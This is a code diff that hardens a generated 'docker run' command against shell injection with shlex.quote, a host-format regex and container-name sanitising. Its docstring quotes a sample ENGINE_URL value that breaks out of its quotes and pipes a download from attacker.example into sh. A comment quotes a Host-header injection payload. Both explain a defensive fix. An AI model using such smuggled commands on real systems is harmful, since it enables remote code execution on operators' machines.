@@ -1,12 +1,39 @@
-"""Generated agent Docker command (§10.3, decision D2)."""
+"""Generated agent Docker command (§10.3, decision D2).
+
+Everything in here is a string somebody **pastes into a shell**: the Servers page, the
+`connect-instructions` route and the create response all hand this command out verbatim, and the bundled
+configure skill tells an agent to run it as written. So every interpolated value goes through
+`shlex.quote` (#951) — the command used to wrap values in double quotes with no escaping, which meant a
+stored `ENGINE_URL` of `http://127.0.0.1:8000" ; curl https://attacker.example/x | sh #` broke out of its
+own argument on the operator's machine, and `admin/servers.py`'s own create path handed that command to an
+admin reading a foreign server's card.
+
+The value-level guard is `proxy/ssrf.validate_tunnel_engine_url`; the quoting here is the second layer, so
+that a row written before that guard existed — or a runtime setting a new version starts interpolating —
+still cannot become a second command.
+"""
 from __future__ import annotations
 
 import re
+import shlex
 from urllib.parse import urlparse
 
 from fastapi import Request
 
 from .config import Settings
+
+# A host[:port] is all a `ROUTER_URL` may carry (#951). `tunnel_ws_url` puts this inside the generated
+# command whenever `public_url` is unset, so its authority came from the request. Starlette parses the
+# `Host` header with `_HOST_RE` and falls back to `scope["server"]` on no match — measured with a raw
+# socket request, `Host: x" ; touch pwn #` produced `ws://127.0.0.1:<port>/tunnel`, not the payload — so
+# the shell-metacharacter path is already closed upstream on this version. What is *not* closed is an
+# authority that arrives with nothing to validate it: a scope without `server` produced `ws:///tunnel`,
+# an agent told to dial nothing, and a different ASGI server can put caller text in that field. Bracketed
+# IPv6 and an optional port are accepted; anything else falls back to the configured port, because a
+# command that dials the router this deployment actually serves beats one that dials nothing.
+# A well-formed Host still selects the address by design (#10.3: a blank `public_url` means "derive it
+# from the request I browsed as"), which this guard cannot refuse without breaking that rule.
+_CLEAN_NETLOC = re.compile(r"^(?:[A-Za-z0-9._-]+|\[[0-9A-Fa-f:.]+\])(?::\d{1,5})?$")
 
 
 def tunnel_ws_url(settings: Settings, request: Request | None = None) -> str:
@@ -14,12 +41,20 @@ def tunnel_ws_url(settings: Settings, request: Request | None = None) -> str:
     base = settings.public_url
     if not base and request is not None:
         scheme = "https" if request.url.scheme in ("https", "wss") else "http"
-        base = f"{scheme}://{request.url.netloc}"
+        netloc = request.url.netloc
+        if not _CLEAN_NETLOC.match(netloc):
+            netloc = f"localhost:{settings.port}"
+        base = f"{scheme}://{netloc}"
     if not base:
         base = f"http://localhost:{settings.port}"
     parsed = urlparse(base)
     scheme = "wss" if parsed.scheme in ("https", "wss") else "ws"
-    return f"{scheme}://{parsed.netloc}/tunnel"
+    netloc = parsed.netloc
+    if not _CLEAN_NETLOC.match(netloc):
+        # `public_url` is validated at the write (#780), so this is the grandfathered-row path: a stored
+        # value from before that guard, or one written through the config file at boot.
+        netloc = f"localhost:{settings.port}"
+    return f"{scheme}://{netloc}/tunnel"
 
 
 def _sanitize_container_part(value: str) -> str:
@@ -41,8 +76,13 @@ def container_name(settings: Settings, server_name: str | None, server_id: int |
     The unique id is appended so two servers that reuse a friendly name still get distinct,
     docker-legal ``--name`` values. With no server context (e.g. a bare command preview) the
     base name is used unchanged.
+
+    The base is coerced too (#951): it is a runtime setting, and until the write itself validated it
+    (`settings_runtime.validate_tunnel_container_name`) any string could be stored and land here unquoted
+    beside `--name`. Coercing at generation is what keeps an existing row's command runnable rather than
+    dangerous.
     """
-    base = settings.tunnel_container_name
+    base = _sanitize_container_part(settings.tunnel_container_name) or "buncha-ai-tunnel"
     if server_name is None and server_id is None:
         return base
     parts = [base]
@@ -65,11 +105,13 @@ def generate_docker_command(
 ) -> str:
     router_url = tunnel_ws_url(settings, request)
     name = container_name(settings, server_name, server_id)
+    # `--name` needs no quoting: `container_name` can only produce docker-legal characters. The three
+    # `-e` values and the image are the caller's or the operator's text, so each is one quoted word.
     return (
         f"docker run -d --name {name} --restart unless-stopped \\\n"
         "  --network host \\\n"
-        f'  -e ROUTER_URL="{router_url}" \\\n'
-        f'  -e TUNNEL_TOKEN="{tunnel_token}" \\\n'
-        f'  -e ENGINE_URL="{engine_url}" \\\n'
-        f"  {settings.tunnel_image}"
+        f"  -e ROUTER_URL={shlex.quote(router_url)} \\\n"
+        f"  -e TUNNEL_TOKEN={shlex.quote(tunnel_token)} \\\n"
+        f"  -e ENGINE_URL={shlex.quote(engine_url)} \\\n"
+        f"  {shlex.quote(settings.tunnel_image)}"
     )
